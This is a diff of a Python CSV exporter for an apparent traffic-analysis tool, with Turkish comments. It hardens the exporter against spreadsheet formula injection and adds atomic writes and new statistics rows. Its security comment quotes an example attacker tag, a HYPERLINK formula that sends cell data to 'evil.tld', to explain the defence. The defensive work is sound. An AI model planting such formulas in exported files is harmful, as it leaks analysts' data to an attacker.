@@ -27,15 +27,18 @@ import json
 import logging
 import re
 from collections.abc import Iterable, Sequence
+from dataclasses import asdict
 from datetime import UTC, datetime
 from pathlib import Path
 from typing import Any, ClassVar, Final
 
+from modules.atomic_write import replace_when_done
 from modules.exporters.base import Exporter, ExportError, ExportPayload
 from modules.exporters.json_exporter import _json_default
 from modules.intel_consensus import summarize_threat_intel
 from modules.models import AnalysisDetails, GeneralStatistics, ThreatFinding
 from modules.output_paths import display_name
+from modules.presentation import format_risk_level
 
 logger = logging.getLogger(__name__)
 
@@ -87,23 +90,15 @@ _THREAT_INTEL_HEADER: Final[tuple[str, ...]] = (
 
 _STATISTICS_HEADER: Final[tuple[str, ...]] = ("category", "key", "value")
 
-# GÜVENLİK: CSV formül enjeksiyonu (CWE-1236). Excel/LibreOffice, bir hücrenin
-# içeriği bu karakterlerden biriyle başlıyorsa onu VERİ değil FORMÜL olarak
-# değerlendirir. `csv.writer` bu duruma karşı koruma sağlamaz -- yalnızca
-# tırnaklar, elektronik tablo ise tırnağı ayrıştırma sırasında zaten kaldırır.
+# GÜVENLİK: CSV formül enjeksiyonu (CWE-1236). Excel ve LibreOffice bu karakterlerle başlayan
+# hücreyi FORMÜL sayar; `csv.writer` buna karşı korumaz.
 #
-# Bu çıktıdaki hücrelerin bir kısmı dış kaynaklıdır: `categories` sütunu
-# AlienVault OTX'in pulse etiketlerinden gelir ve bunlar topluluk tarafından
-# yazılan SERBEST METİNDİR. Ücretsiz bir OTX hesabı açan saldırgan, kendi
-# IP'sini içeren bir pulse'a `=HYPERLINK("https://evil.tld/?d="&A1,"Aç")` gibi
-# bir etiket koyup o IP ile trafik üretirse, capture'ı analiz eden kişi CSV'yi
-# Excel'de açtığında formül çalışır: adli tablodaki veri saldırganın sunucusuna
-# sızdırılabilir ya da DDE ile komut çalıştırma istemi gösterilebilir.
+# Hücrelerin bir kısmı dış kaynaklıdır: OTX etiketleri topluluğun yazdığı serbest metindir.
+# Saldırgan kendi IP'sine `=HYPERLINK("https://evil.tld/?d="&A1,"Aç")` etiketi koyup o IP ile
+# trafik üretirse, tabloyu açan kişinin verisi dışarı sızabilir.
 #
-# Sanitizasyon tek tek sütunlara değil, `_write_csv` içinde TÜM hücrelere
-# uygulanır: böylece bugün güvenli olan sütunlar (ör. IP ile başlayan
-# `description`) ileride değişse ya da yeni bir sütun eklense bile koruma
-# kendiliğinden geçerli olur -- güvenlik tesadüfe değil kurguya bağlansın.
+# Koruma sütun sütun değil `_write_csv` içinde BÜTÜN hücrelere uygulanır; yeni bir sütun da
+# kendiliğinden korunur.
 _FORMULA_TRIGGER_PREFIXES: Final[tuple[str, ...]] = ("=", "+", "-", "@", "\t", "\r")
 
 # Tek tırnak öneki elektronik tablolarda "bunu metin olarak ele al" anlamına
@@ -113,6 +108,10 @@ _FORMULA_TRIGGER_PREFIXES: Final[tuple[str, ...]] = ("=", "+", "-", "@", "\t", "
 _CONTROL_CHARACTERS: Final = re.compile(r"[\x00-\x08\x0b\x0c\x0e-\x1f\x7f-\x9f]")
 
 _FORMULA_ESCAPE_PREFIX: Final[str] = "'"
+
+# Türkçe Excel'in ayracı `;`'dir. Dosya öyle açılınca hücrenin İÇİNDEKİ `;=1+1` yeni bir hücre olur;
+# tırnaklama bunu önlemez, çünkü tırnak yalnız hücrenin en başında geçerlidir.
+_INNER_FORMULA: Final = re.compile(r"""(?<=[;\t\r\n])(?=["']*[=+\-@])""")
 
 
 def _defuse_formula(value: Any) -> Any:
@@ -126,25 +125,18 @@ def _defuse_formula(value: Any) -> Any:
         return value
     # Uçbirimde açılan CSV'de ESC/BEL ekranı değiştirebilir; DNS adı bunları saldırgandan taşır.
     value = _CONTROL_CHARACTERS.sub(lambda match: f"\\x{ord(match.group()):02x}", value)
+    value = _INNER_FORMULA.sub(_FORMULA_ESCAPE_PREFIX, value)
     if not value.startswith(_FORMULA_TRIGGER_PREFIXES):
         return value
     return _FORMULA_ESCAPE_PREFIX + value
 
 
 def _epoch_to_iso(epoch: float | None) -> str:
-    """Epoch zamanı UTC'de, ofset taşıyan ISO 8601 metnine çevirir.
+    """Epoch zamanını UTC'de, ofset taşıyan ISO 8601 metnine çevirir.
 
-    ``None`` ve parser'ın bozuk zaman damgası sentinel'i (``0.0``) boş hücreye
-    çevrilir: 1970-01-01 yazmak, capture'da gerçekten o tarihte bir olay varmış
-    izlenimi verir (bkz. statistics.py'deki aynı gerekçe).
-
-    UTC seçilmesi bilinçlidir: HTML ve PDF raporlar zaman damgalarını UTC
-    olarak basıyor (bkz. presentation._format_timestamp_value). CSV yerel saati
-    kullandığında aynı bulgu iki çıktıda farklı duvar saati gösteriyordu --
-    ofset yazıldığı için belirsizlik yoktu ama iki adli belgeyi yan yana
-    koyan analist için gereksiz bir uyuşmazlıktı. Ayrıca yerel saat, dosyayı
-    ÜRETEN makinenin saat dilimine bağlıdır: aynı capture farklı makinelerde
-    farklı CSV üretirdi.
+    ``None`` ve bozuk zaman damgası (``0.0``) boş hücre olur; 1970-01-01 yazmak kayıtta o tarihte
+    bir olay varmış izlenimi verirdi. HTML ve PDF gibi UTC kullanılır: yerel saat, aynı kayıttan
+    farklı makinelerde farklı CSV üretirdi.
     """
     if not epoch:
         return ""
@@ -197,6 +189,11 @@ class CSVExporter(Exporter):
                 [
                     ("source", "file_name", display_name(payload.source_file)),
                     ("source", "sha256", payload.sha256 or ""),
+                    ("risk", "risk_level", format_risk_level(
+                        payload.risk_summary.risk_level, payload.details, payload.statistics.capture_notes
+                    )),
+                    ("risk", "risk_score", payload.risk_summary.risk_score),
+                    ("risk", "total_findings", payload.risk_summary.total_findings),
                     *self._detail_rows(payload.details),
                     *self._statistics_rows(payload.statistics),
                 ],
@@ -214,7 +211,10 @@ class CSVExporter(Exporter):
         her satırın arasına boş satır girer (\\r\\r\\n).
         """
         try:
-            with output_path.open("w", encoding=_CSV_ENCODING, newline="") as handle:
+            with (
+                replace_when_done(output_path) as temporary,
+                temporary.open("w", encoding=_CSV_ENCODING, errors="backslashreplace", newline="") as handle,
+            ):
                 writer = csv.writer(handle)
                 writer.writerow(header)
                 # Her hücre tek bir noktadan geçer (bkz. _defuse_formula):
@@ -298,6 +298,10 @@ class CSVExporter(Exporter):
             ("setting", name, "; ".join(map(str, value)) if isinstance(value, (list, tuple)) else value)
             for name, value in details.settings.items()
         ]
+        rows += [
+            ("setting_changed_default", name, "; ".join(map(str, value)) if isinstance(value, (list, tuple)) else value)
+            for name, value in details.changed_settings.items()
+        ]
         return rows
 
     @staticmethod
@@ -307,6 +311,7 @@ class CSVExporter(Exporter):
             ("summary", "total_packets", stats.total_packets),
             ("summary", "total_bytes", stats.total_bytes),
             ("summary", "duplicate_packets_excluded", stats.duplicate_packets),
+            ("summary", "partly_read_http_requests", stats.partly_read_requests),
             ("summary", "capture_duration_seconds", f"{stats.capture_duration:.6f}"),
             ("summary", "first_packet_time_epoch", stats.first_packet_time or ""),
             ("summary", "last_packet_time_epoch", stats.last_packet_time or ""),
@@ -338,6 +343,15 @@ class CSVExporter(Exporter):
         for category, entries in top_lists:
             for key, value in entries:
                 rows.append((category, str(key), value))
+
+        for position, connection in enumerate(stats.top_connections, 1):
+            rows += [("top_connection", f"{position}.{key}", value) for key, value in asdict(connection).items()]
+        rows.append(("summary", "tls_site_count", stats.tls_site_count))
+        for position, site in enumerate(stats.tls_sites, 1):
+            rows += [
+                ("tls_site", f"{position}.{key}", "" if value is None else value)
+                for key, value in asdict(site).items()
+            ]
 
         # Zaman çizelgesi ham çözünürlükte (bucket başına bir satır) yazılır.
         # Rapordaki tablo okunabilirlik için yeniden örneklenir; CSV'de bu
